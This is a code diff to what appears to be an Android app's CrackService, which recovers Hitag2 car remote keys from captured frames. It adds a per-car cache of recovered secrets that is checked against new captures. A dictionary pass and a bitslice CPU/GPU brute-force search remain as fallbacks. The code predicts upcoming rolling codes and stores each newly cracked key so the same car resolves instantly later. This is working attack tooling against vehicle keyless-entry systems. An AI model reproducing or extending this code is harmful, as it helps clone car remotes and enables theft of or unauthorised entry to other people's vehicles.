@@ -67,9 +67,36 @@ class CrackService : Service() {
 
             try {
             val cores = Runtime.getRuntime().availableProcessors()
-            // 1) fast dictionary pass -> ABSOLUTE 48-bit key (+epoch). 2) on a miss, the bitslice full search -> clone secret.
             var absKey: ByteArray? = null
+            var cloneRes: ByteArray? = null
+            var gpuUsed = false
+            var fromCache = false
+            // predictions anchor to the current capture's frame-0; a cached clone secret must anchor
+            // to the frame-0 it was solved against instead (an absolute key needs no anchor).
+            var anchorBtn = btn[0]
+            var anchorCtrl = ctrl[0]
+
+            // 0) already recovered on this phone? A car cracked before resolves instantly — no factory
+            // dictionary, no minutes-long bitslice. Verified against THIS capture's frames before trust.
             if (NativeSolver.available && !CrackState.cancelRequested) {
+                val cached = RecoveredKeyStore.find(RecoveredKeyStore.load(applicationContext), uid)
+                if (cached != null) {
+                    val ok = RecoveredKeyStore.reproducesAll(cached, btn, ctrl, hop) { r, b, c ->
+                        runCatching {
+                            if (r.absolute) NativeSolver.predictKey(uid.toInt(), r.key, r.epoch, b, c)
+                            else NativeSolver.predict(uid.toInt(), r.key, r.f0btn, r.f0ctrl, b, c)
+                        }.getOrDefault(0L)
+                    }
+                    if (ok) {
+                        fromCache = true
+                        if (cached.absolute) { absKey = cached.key; CrackState.epoch = cached.epoch }
+                        else { cloneRes = cached.key; anchorBtn = cached.f0btn; anchorCtrl = cached.f0ctrl }
+                    }
+                }
+            }
+
+            // 1) fast dictionary pass -> ABSOLUTE 48-bit key (+epoch). 2) on a miss, the bitslice full search -> clone secret.
+            if (!fromCache && NativeSolver.available && !CrackState.cancelRequested) {
                 val d = runCatching { NativeSolver.dict(uid.toInt(), btn, ctrl, hop, cores) }.getOrNull()
                 if (d != null && d.size >= 10) {
                     absKey = d.copyOfRange(0, 6)
@@ -77,9 +104,7 @@ class CrackService : Service() {
                         ((d[8].toInt() and 0xFF) shl 8) or (d[9].toInt() and 0xFF)
                 }
             }
-            var cloneRes: ByteArray? = null
-            var gpuUsed = false
-            if (absKey == null && NativeSolver.available && !CrackState.cancelRequested) {
+            if (!fromCache && absKey == null && NativeSolver.available && !CrackState.cancelRequested) {
                 CrackState.phaseDict = false
                 // GPU-first (opt-in via GpuHitag2.ENABLED): watchdog-chunked, thermal/battery-gated, each
                 // state crypto-verified on host. Default OFF — on tested mobile GPUs the CPU bitslice is
@@ -116,7 +141,7 @@ class CrackService : Service() {
                 // predict a target code relative to frame0 (clone) or from the absolute key+epoch
                 fun predictAt(tb: Int, tc: Int): Long = runCatching {
                     if (isAbs) NativeSolver.predictKey(uid.toInt(), res, CrackState.epoch, tb, tc)
-                    else NativeSolver.predict(uid.toInt(), res, btn[0], ctrl[0], tb, tc)
+                    else NativeSolver.predict(uid.toInt(), res, anchorBtn, anchorCtrl, tb, tc)
                 }.getOrDefault(0L)
                 // verify: how many captured frames the key reproduces exactly
                 val exact = (0 until hop.size).count { predictAt(btn[it], ctrl[it]) == (hop[it] and 0xFFFFFFFFL) }
@@ -127,8 +152,18 @@ class CrackService : Service() {
                 CrackState.predicted = CrackState.predictedCodes?.firstOrNull()?.second
                 CrackState.result = res
                 CrackState.absoluteKey = isAbs
-                CrackState.method = if (isAbs) "dictionary" else if (gpuUsed) "bitslice (GPU)" else "bitslice"
+                CrackState.method = if (fromCache) "cache" else if (isAbs) "dictionary" else if (gpuUsed) "bitslice (GPU)" else "bitslice"
                 CrackState.done = true
+                // persist a freshly recovered key so this car never sweeps again (cache hits are already stored)
+                if (!fromCache) runCatching {
+                    RecoveredKeyStore.record(
+                        applicationContext,
+                        RecoveredKeyStore.Record(
+                            uid = uid, key = res, absolute = isAbs, epoch = CrackState.epoch,
+                            f0btn = btn[0], f0ctrl = ctrl[0], ts = System.currentTimeMillis(),
+                        ),
+                    )
+                }
                 HistoryStore.log(
                     "crack",
                     "Hitag2 0x%08X".format(CrackState.jobUid),
